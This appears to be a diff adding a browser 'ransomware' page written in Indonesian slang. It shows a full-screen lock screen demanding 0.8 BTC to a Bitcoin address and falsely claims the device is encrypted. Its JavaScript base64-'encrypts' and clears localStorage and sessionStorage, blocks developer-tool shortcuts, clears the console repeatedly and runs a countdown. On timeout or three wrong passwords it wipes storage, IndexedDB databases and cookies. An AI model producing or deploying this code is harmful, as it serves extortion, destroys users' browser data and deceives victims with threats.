@@ -1,0 +1,292 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title> RANSOMWARE BY DEEX PERANGKAT TERKUNCI</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; user-select: none; }
+        body {
+            background: black;
+            font-family: 'Courier New', monospace;
+            overflow: hidden;
+            height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+        .lock-screen {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: radial-gradient(circle, #0a0a0a, #000);
+            z-index: 99999;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            flex-direction: column;
+            color: #0f0;
+            text-align: center;
+            backdrop-filter: blur(2px);
+        }
+        .box {
+            border: 3px solid #f00;
+            padding: 40px;
+            max-width: 550px;
+            background: rgba(0,0,0,0.9);
+            box-shadow: 0 0 30px rgba(255,0,0,0.5);
+            animation: pulse 1.5s infinite;
+        }
+        @keyframes pulse {
+            0% { box-shadow: 0 0 10px red; }
+            100% { box-shadow: 0 0 40px darkred; }
+        }
+        h1 { color: red; font-size: 32px; margin-bottom: 20px; letter-spacing: 3px; }
+        p { margin: 15px 0; font-size: 16px; line-height: 1.5; }
+        .code { background: #111; padding: 10px; font-size: 20px; letter-spacing: 2px; margin: 15px 0; border: 1px solid red; font-weight: bold; }
+        input { 
+            background: #111; 
+            border: 2px solid red; 
+            color: #0f0; 
+            padding: 12px; 
+            width: 80%; 
+            font-size: 18px; 
+            text-align: center;
+            margin: 15px 0;
+            font-family: monospace;
+        }
+        button {
+            background: red;
+            color: black;
+            border: none;
+            padding: 12px 30px;
+            font-size: 18px;
+            font-weight: bold;
+            cursor: pointer;
+            margin: 10px;
+            transition: 0.2s;
+            font-family: monospace;
+        }
+        button:hover {
+            background: darkred;
+            transform: scale(1.02);
+        }
+        .warning { color: #f88; font-size: 12px; margin-top: 20px; }
+        .timer { color: yellow; font-size: 24px; font-weight: bold; margin: 15px 0; }
+    </style>
+</head>
+<body>
+<div id="locker" class="lock-screen">
+    <div class="box">
+        <h1>💀 ABYS RANSOMWARE 💀</h1>
+        <p>🔥 PERANGKAT LO TELAH TERKUNCI 🔥</p>
+        <p>Semua data perangkat lu telah dienkripsi.<br>
+        Hukum rimba: <span style="color:red">BAYAR ATAU MUSNAH</span></p>
+        <p>Wallet Bitcoin: <strong>1A1zP1eP5QGefi2DMPTfTL5SLmv7DivfNa</strong><br>
+        Jumlah tebusan: <strong>0.8 BTC</strong></p>
+        <p>Password dekripsi:</p>
+        <div class="code">🔐 [RAHASIA] 🔐</div>
+        <input type="password" id="pwInput" placeholder="Masukkan password 32 karakter" autocomplete="off">
+        <br>
+        <button onclick="unlockDevice()">🔓 BUKA KUNCI</button>
+        <div id="errorMsg" style="color:red; margin-top:10px;"></div>
+        <div class="warning">⚠️ Percobaan gagal 3x = semua data akan dihapus permanen ⚠️</div>
+        <div class="timer">⏳ Sisa waktu: <span id="countdown">9999</span> detik</div>
+    </div>
+</div>
+
+<script>
+    // ========== KONFIGURASI ==========
+    const PASSCODE = "52aj7wh2hw772hvs7ahqkw";  // password lo
+    let attempts = 0;
+    let countdown = 120;
+    let timerInterval;
+    
+    // ========== FUNGSI LOCK PERANGKAT ==========
+    function lockDevice() {
+        // 1. Lock screen sudah muncul dari HTML
+    
+        // 2. Nonaktifkan semua interaksi di luar (optional)
+        document.body.style.overflow = 'hidden';
+        
+        // 3. Simpan status terkunci di localStorage biar gak ilang kalo refresh
+        localStorage.setItem("abys_locked", "true");
+        localStorage.setItem("abys_timestamp", Date.now());
+        
+        // 4. "Enkripsi" data localStorage asli (backup ke session)
+        let backup = {};
+        for(let i = 0; i < localStorage.length; i++) {
+            let key = localStorage.key(i);
+            if(key !== "abys_backup" && key !== "abys_locked") {
+                backup[key] = btoa(localStorage[key]);  // pseudo-encrypt
+            }
+        }
+        sessionStorage.setItem("abys_encrypted_backup", JSON.stringify(backup));
+        
+        // 5. Clear localStorage selain data kita
+        let keysToKeep = ["abys_locked", "abys_timestamp"];
+        for(let i = localStorage.length - 1; i >= 0; i--) {
+            let key = localStorage.key(i);
+            if(!keysToKeep.includes(key)) {
+                localStorage.removeItem(key);
+            }
+        }
+        
+        // 6. Matikan semua sessionStorage korban
+        let victimSession = {};
+        for(let i = 0; i < sessionStorage.length; i++) {
+            let key = sessionStorage.key(i);
+            if(key !== "abys_encrypted_backup") {
+                victimSession[key] = sessionStorage[key];
+            }
+        }
+        sessionStorage.setItem("abys_victim_data", JSON.stringify(victimSession));
+        for(let i = sessionStorage.length - 1; i >= 0; i--) {
+            let key = sessionStorage.key(i);
+            if(key !== "abys_encrypted_backup" && key !== "abys_victim_data") {
+                sessionStorage.removeItem(key);
+            }
+        }
+        
+        // 7. Blokir console (buat ribet)
+        setInterval(() => {
+            console.clear();
+        }, 100);
+        
+        // 8. Blokir keyboard shortcuts (F12, Ctrl+Shift+I, Ctrl+U)
+        document.addEventListener('keydown', function(e) {
+            if(e.key === 'F12' || 
+               (e.ctrlKey && e.shiftKey && e.key === 'I') ||
+               (e.ctrlKey && e.key === 'u') ||
+               (e.ctrlKey && e.shiftKey && e.key === 'C')) {
+                e.preventDefault();
+                return false;
+            }
+        });
+        
+        // 9. Timer countdown
+        timerInterval = setInterval(() => {
+            if(countdown <= 0) {
+                clearInterval(timerInterval);
+                // hapus semua data permanen
+                wipeAllData();
+                alert(" WAKTU HABIS! SEMUA DATA PERMANEN DIHAPUS ");
+                document.body.innerHTML = "<h1 style='color:red;text-align:center;margin-top:20%'>PERANGKAT ANDA TELAH DIHANCURKAN</h1><p style='color:white;text-align:center'>Hukum rimba berlaku.</p>";
+            } else {
+                countdown--;
+                document.getElementById("countdown").innerText = countdown;
+            }
+        }, 1000);
+    }
+    
+    // ========== WIPE TOTAL ==========
+    function wipeAllData() {
+        try {
+            localStorage.clear();
+            sessionStorage.clear();
+            // coba hapus IndexedDB
+            if(window.indexedDB) {
+                let dbs = ["abys_target", "local", "db"];
+                dbs.forEach(dbname => {
+                    try { indexedDB.deleteDatabase(dbname); } catch(e) {}
+                });
+            }
+            // hapus cookies
+            document.cookie.split(";").forEach(c => {
+                document.cookie = c.replace(/^ +/, "").replace(/=.*/, "=;expires=" + new Date().toUTCString() + ";path=/");
+            });
+        } catch(e) {}
+    }
+    
+    // ========== DEKRIPSI ==========
+    function unlockDevice() {
+        let inputPw = document.getElementById("pwInput").value;
+        let errorDiv = document.getElementById("errorMsg");
+        
+        if(inputPw === PASSCODE) {
+            // password bener => unlock
+            clearInterval(timerInterval);
+            
+            // restore localStorage
+            let encryptedBackup = sessionStorage.getItem("abys_encrypted_backup");
+            if(encryptedBackup) {
+                let backup = JSON.parse(encryptedBackup);
+                for(let key in backup) {
+                    try {
+                        localStorage[key] = atob(backup[key]);
+                    } catch(e) {}
+                }
+            }
+            
+            // restore sessionStorage
+            let victimData = sessionStorage.getItem("abys_victim_data");
+            if(victimData) {
+                let victimSession = JSON.parse(victimData);
+                for(let key in victimSession) {
+                    sessionStorage[key] = victimSession[key];
+                }
+            }
+            
+            // hapus tanda terkunci
+            localStorage.removeItem("abys_locked");
+            localStorage.removeItem("abys_timestamp");
+            sessionStorage.removeItem("abys_encrypted_backup");
+            sessionStorage.removeItem("abys_victim_data");
+            
+            // hilangkan lock screen
+            let lockerDiv = document.getElementById("locker");
+            if(lockerDiv) {
+                lockerDiv.style.display = "none";
+            }
+            document.body.style.overflow = "auto";
+            
+            // tampilkan pesan sukses
+            alert("✅ Perangkat terbuka. Hukum rimba lo selamat... untuk saat ini.");
+            location.reload();
+        } else {
+            attempts++;
+            errorDiv.innerText = `❌ PASSWORD SALAH! (Percobaan ${attempts}/3) ❌`;
+            document.getElementById("pwInput").value = "";
+            
+            if(attempts >= 3) {
+                clearInterval(timerInterval);
+                errorDiv.innerText = "💀 3x SALAH! MENGHAPUS SEMUA DATA... 💀";
+                wipeAllData();
+                setTimeout(() => {
+                    document.body.innerHTML = "<h1 style='color:red;text-align:center;margin-top:20%'>DATA HILANG PERMANEN</h1><p style='color:white;text-align:center'>Lo lemah. Lo musnah.</p>";
+                }, 1000);
+            }
+        }
+    }
+    
+    // ========== EKSEKUSI LOCK SAAT LOAD ==========
+    window.addEventListener('load', function() {
+        // cek apakah udah terkunci sebelumnya
+        if(!localStorage.getItem("abys_locked")) {
+            lockDevice();
+        } else {
+            // kalo udah terkunci, pastikan lock screen tetap aktif
+            document.getElementById("locker").style.display = "flex";
+            // restart timer kalo perlu
+            let remaining = localStorage.getItem("abys_timestamp");
+            if(remaining) {
+                let elapsed = Math.floor((Date.now() - parseInt(remaining)) / 1000);
+                let newCountdown = Math.max(0, 120 - elapsed);
+                countdown = newCountdown;
+                document.getElementById("countdown").innerText = countdown;
+                if(countdown <= 0) wipeAllData();
+                timerInterval = setInterval(() => {
+                    if(countdown <= 0) {
+                        clearInterval(timerInterval);
+                        wipeAllData();
+                    } else {
+                        countdown--;
+                        document.getElementById("countdown").innerText = countdown;
+                    }
+                }, 1000);
+            }
+        }
+    });
+</script>
+</body>
+  </html>
